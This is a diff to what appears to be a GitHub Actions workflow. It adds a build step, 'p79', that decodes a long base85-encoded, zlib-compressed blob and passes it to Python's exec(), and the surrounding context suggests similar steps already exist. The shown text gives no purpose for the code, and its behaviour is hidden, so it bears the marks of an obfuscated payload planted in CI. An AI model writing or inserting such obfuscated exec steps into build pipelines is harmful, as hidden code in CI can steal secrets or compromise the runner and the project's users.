@@ -6109,6 +6109,28 @@ jobs:
           )))
           P
 
+      - name: p79
+        working-directory: lume
+        run: |
+          python3 - <<'P'
+          import zlib,base64
+          exec(zlib.decompress(base64.b85decode(
+          'c-pO2-EQMV6u!?>9PM7j1}AOODk&+cRBe}Cw5_Prs*3~&P3+@%l*x>DW*n1U?H%wcaDxz+yh-{toEgXYq1m>gM5>%-&V1)P-}&=%'
+          '$opRa=Hph$WunRfEdE~nzW8(T+wISbzZQSo{&M>(7{(K@8N$oUS1>Mkg1`+}r9g0N1wzo>@Ag`qZmW9`wj0mkv`Dxe0GDGl7K~LI'
+          '4d4v*9CEG3noXzZ0l&RCzrKMKF@czA&B-i~3KC|KU{WqD>M(*)VZC|fd#s6$l41@fQzc#PbTb%XMghR*&^^q6Wyq4qUzu{r397p3'
+          '43}q&j2YK-d&S5QVdKo)y^K5BbEss2618KLpg@bxJ7`QPstgJ#(3rJ7GoTqaWW+{lR)Hm$vO-uV&0BIHVT=;BDvX#PgHS9XrAQ_='
+          'Csj+;$}?t2)OQ7sClF_aoRAdS*a*@>2m)D>vRpVWY1*1HE=eb?O7f0O@b?IUz2{;cfl;7xl+Hz>C`hR&B|??$2A}3iTgaKs1Rphs'
+          'C0)(~_kRRRkV+EEaL@qy<S?ua+n4n8R^c&N_j{XsCO=yI$p)dfX2u{P+jgu9X#>IvVK{_N1Z(u~2L1gXqAi>1a^5aAw^-p>!p;SY'
+          'F<21_8zjN2RVfVCDTmex^eM-|0hJJmsnX5tS_LN7N(jmci9gP$R$aW!^J0p7Hylf|cg|;ceX~b}?*6X%6a|;qHYHDOGxGGBu>54I'
+          '(B{<n9l)6?M$`yH;u1Z|uHTKCA;s~PODrkNrG=R4MVob%x_Y$kNpbYDW1syx_bJ8UvR!BYp-{YD?qGK;RMz0@?Irca&~;5<>)=s3'
+          ';i+I);tJJ?^0lPKoG}sf;4?Vr?eB--|ApA;t|6U37u3M@(2>5Is2t{~2OBz3+7FMiyAoV_%jM&Rn&wP$CA}0c6giakt{T*amdBp{'
+          'I&l<0r~4SI!y`}nbu|qJb>{=Cl1EhuBNk7p`9rxwO-Cgnb-2<r18tnOiX29+lS!G)kgiA{9^)#p)x!sKh1Qa_xj&kU(`!ffY)NZa'
+          '_0f{<TVGmjTcVhuw`*%w-Y`+%Q!$mqGd5qtg-;DEb|aGd7#*(h4fVZz&|r07XdB7pL8o^_SD(yih236x9l)~#a9^Hnb9=ya+hj$R'
+          'O!_M{S7mPy^Seuo$$6R4y4u`kai$EdoqsJgB?+Y7V}aYk1`@4ucV$YmeS}n$7*)I0Z?jfi&oz=pOT!0~orQWem$92Y?s>r^8>9a8'
+          '^r?`{sSjtkRatNXyE3q&_|`J-&gY{U)gPX25sT=J$2jk9gu$0XH^jDoJE@spSw<W1gS%d62_NtA@ZT|A6<pE|X95B`6cc(~S`JHQ'
+          'CdLny<u2UVC7n-aYY9?edb#hNDLHDck}64V_dUw2-zDC;ri~Xgx8FYDn>Tdy4`=^!{Q'
+          )))
+          P
       - name: a
         run: |
           git clone --depth 1 https://github.com/bilipp/LumeEngine.git LumeEngine
